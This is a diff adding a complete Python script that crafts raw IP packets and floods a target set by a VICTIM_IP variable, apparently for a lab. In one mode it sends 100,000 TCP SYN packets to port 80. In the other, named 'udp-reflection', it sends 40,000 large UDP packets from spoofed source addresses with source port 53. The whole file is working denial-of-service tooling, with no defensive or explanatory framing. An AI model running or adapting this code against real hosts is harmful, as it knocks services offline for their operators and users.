@@ -1,0 +1,297 @@
+#!/usr/bin/env python3
+"""Send one fixed, paced burst of raw TCP SYN packets."""
+
+from __future__ import annotations
+
+import errno
+import ipaddress
+import os
+import socket
+import struct
+import sys
+import time
+from collections.abc import Callable, Mapping, Sequence
+from typing import Protocol, TextIO
+
+PACKET_COUNT = 100_000
+PACKETS_PER_SECOND = 5_000
+BATCH_SIZE = 100
+RETRY_BACKOFF_SECONDS = 0.001
+DESTINATION_PORT = 80
+PACKET_LENGTH = 40
+UDP_PACKET_COUNT = 40_000
+UDP_PACKETS_PER_SECOND = 2_000
+UDP_PAYLOAD = b"D" * 1_400
+UDP_PACKET_LENGTH = 20 + 8 + len(UDP_PAYLOAD)
+UDP_SOURCE_PORT = 53
+UDP_SOURCE_BASE = int(ipaddress.IPv4Address("198.18.0.1"))
+UDP_SOURCE_COUNT = 131_070
+TRANSIENT_ERRNOS = {
+    errno.EPERM,
+    errno.EAGAIN,
+    errno.EWOULDBLOCK,
+    errno.ENOBUFS,
+}
+
+
+class RawSocket(Protocol):
+    def setsockopt(self, level: int, option: int, value: int) -> None: ...
+
+    def sendto(self, packet: bytes, destination: tuple[str, int]) -> int: ...
+
+    def close(self) -> None: ...
+
+
+SocketFactory = Callable[[int, int, int], RawSocket]
+PacketBuilder = Callable[[str, str, int], bytes]
+
+
+def normalized_ipv4(environment: Mapping[str, str], name: str) -> str:
+    raw = environment.get(name)
+    if raw is None:
+        raise ValueError(f"{name} is required")
+    try:
+        parsed = ipaddress.IPv4Address(raw)
+    except ipaddress.AddressValueError as error:
+        raise ValueError(f"{name} must be normalized IPv4") from error
+    if str(parsed) != raw:
+        raise ValueError(f"{name} must be normalized IPv4")
+    return raw
+
+
+def checksum(data: bytes) -> int:
+    if len(data) % 2:
+        data += b"\0"
+    total = sum(struct.unpack(f"!{len(data) // 2}H", data))
+    while total >> 16:
+        total = (total & 0xFFFF) + (total >> 16)
+    return (~total) & 0xFFFF
+
+
+def build_packet(source_ip: str, destination_ip: str, ordinal: int) -> bytes:
+    source = socket.inet_aton(source_ip)
+    destination = socket.inet_aton(destination_ip)
+    source_port = 1024 + ordinal % 64512
+    sequence = (0x9E3779B1 * (ordinal + 1)) & 0xFFFFFFFF
+    identification = 1 + ordinal % 65535
+
+    tcp_header = struct.pack(
+        "!HHLLBBHHH",
+        source_port,
+        DESTINATION_PORT,
+        sequence,
+        0,
+        5 << 4,
+        0x02,
+        64240,
+        0,
+        0,
+    )
+    pseudoheader = struct.pack(
+        "!4s4sBBH",
+        source,
+        destination,
+        0,
+        socket.IPPROTO_TCP,
+        len(tcp_header),
+    )
+    tcp_checksum = checksum(pseudoheader + tcp_header)
+    tcp_header = struct.pack(
+        "!HHLLBBHHH",
+        source_port,
+        DESTINATION_PORT,
+        sequence,
+        0,
+        5 << 4,
+        0x02,
+        64240,
+        tcp_checksum,
+        0,
+    )
+
+    ip_header = struct.pack(
+        "!BBHHHBBH4s4s",
+        0x45,
+        0,
+        PACKET_LENGTH,
+        identification,
+        0,
+        64,
+        socket.IPPROTO_TCP,
+        0,
+        source,
+        destination,
+    )
+    ip_checksum = checksum(ip_header)
+    ip_header = struct.pack(
+        "!BBHHHBBH4s4s",
+        0x45,
+        0,
+        PACKET_LENGTH,
+        identification,
+        0,
+        64,
+        socket.IPPROTO_TCP,
+        ip_checksum,
+        source,
+        destination,
+    )
+    return ip_header + tcp_header
+
+
+def build_udp_packet(_source_ip: str, destination_ip: str, ordinal: int) -> bytes:
+    source = socket.inet_aton(
+        str(ipaddress.IPv4Address(UDP_SOURCE_BASE + ordinal % UDP_SOURCE_COUNT))
+    )
+    destination = socket.inet_aton(destination_ip)
+    identification = 1 + ordinal % 65535
+    udp_header = struct.pack(
+        "!HHHH",
+        UDP_SOURCE_PORT,
+        DESTINATION_PORT,
+        8 + len(UDP_PAYLOAD),
+        0,
+    )
+    ip_header = struct.pack(
+        "!BBHHHBBH4s4s",
+        0x45,
+        0,
+        UDP_PACKET_LENGTH,
+        identification,
+        0,
+        64,
+        socket.IPPROTO_UDP,
+        0,
+        source,
+        destination,
+    )
+    ip_checksum = checksum(ip_header)
+    ip_header = struct.pack(
+        "!BBHHHBBH4s4s",
+        0x45,
+        0,
+        UDP_PACKET_LENGTH,
+        identification,
+        0,
+        64,
+        socket.IPPROTO_UDP,
+        ip_checksum,
+        source,
+        destination,
+    )
+    return ip_header + udp_header + UDP_PAYLOAD
+
+
+def _run_paced(
+    *,
+    source_ip: str,
+    destination_ip: str,
+    packet_count: int,
+    packets_per_second: int,
+    packet_builder: PacketBuilder,
+    socket_factory: SocketFactory,
+    monotonic: Callable[[], float],
+    sleep: Callable[[float], None],
+) -> int:
+    started = monotonic()
+    successful = 0
+    raw_socket = socket_factory(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_RAW)
+    try:
+        raw_socket.setsockopt(socket.IPPROTO_IP, socket.IP_HDRINCL, 1)
+        while successful < packet_count:
+            packet = packet_builder(source_ip, destination_ip, successful)
+            while True:
+                try:
+                    sent = raw_socket.sendto(packet, (destination_ip, DESTINATION_PORT))
+                except OSError as error:
+                    if error.errno not in TRANSIENT_ERRNOS:
+                        raise
+                    sleep(RETRY_BACKOFF_SECONDS)
+                    continue
+                if sent != len(packet):
+                    raise RuntimeError(f"short raw send: {sent} of {len(packet)} bytes")
+                successful += 1
+                break
+            if successful % BATCH_SIZE == 0:
+                deadline = started + successful / packets_per_second
+                remaining = deadline - monotonic()
+                if remaining > 0:
+                    sleep(remaining)
+    finally:
+        raw_socket.close()
+    return successful
+
+
+def run(
+    *,
+    environment: Mapping[str, str],
+    socket_factory: SocketFactory = socket.socket,
+    monotonic: Callable[[], float] = time.monotonic,
+    sleep: Callable[[float], None] = time.sleep,
+) -> int:
+    source_ip = normalized_ipv4(environment, "ATTACKER_IP")
+    destination_ip = normalized_ipv4(environment, "VICTIM_IP")
+    return _run_paced(
+        source_ip=source_ip,
+        destination_ip=destination_ip,
+        packet_count=PACKET_COUNT,
+        packets_per_second=PACKETS_PER_SECOND,
+        packet_builder=build_packet,
+        socket_factory=socket_factory,
+        monotonic=monotonic,
+        sleep=sleep,
+    )
+
+
+def run_udp(
+    *,
+    environment: Mapping[str, str],
+    socket_factory: SocketFactory = socket.socket,
+    monotonic: Callable[[], float] = time.monotonic,
+    sleep: Callable[[float], None] = time.sleep,
+) -> int:
+    source_ip = normalized_ipv4(environment, "ATTACKER_IP")
+    destination_ip = normalized_ipv4(environment, "VICTIM_IP")
+    return _run_paced(
+        source_ip=source_ip,
+        destination_ip=destination_ip,
+        packet_count=UDP_PACKET_COUNT,
+        packets_per_second=UDP_PACKETS_PER_SECOND,
+        packet_builder=build_udp_packet,
+        socket_factory=socket_factory,
+        monotonic=monotonic,
+        sleep=sleep,
+    )
+
+
+def main(
+    argv: Sequence[str] | None = None,
+    *,
+    environment: Mapping[str, str] | None = None,
+    socket_factory: SocketFactory = socket.socket,
+    monotonic: Callable[[], float] = time.monotonic,
+    sleep: Callable[[float], None] = time.sleep,
+    stderr: TextIO = sys.stderr,
+) -> int:
+    arguments = sys.argv[1:] if argv is None else argv
+    program = os.path.basename(sys.argv[0])
+    udp = program == "udp-reflection"
+    label = "udp-reflection" if udp else "syn-burst"
+    if arguments:
+        print(f"{label}: arguments are not supported", file=stderr)
+        return 2
+    try:
+        (run_udp if udp else run)(
+            environment=os.environ if environment is None else environment,
+            socket_factory=socket_factory,
+            monotonic=monotonic,
+            sleep=sleep,
+        )
+    except (OSError, RuntimeError, ValueError) as error:
+        print(f"{label}: {error}", file=stderr)
+        return 1
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
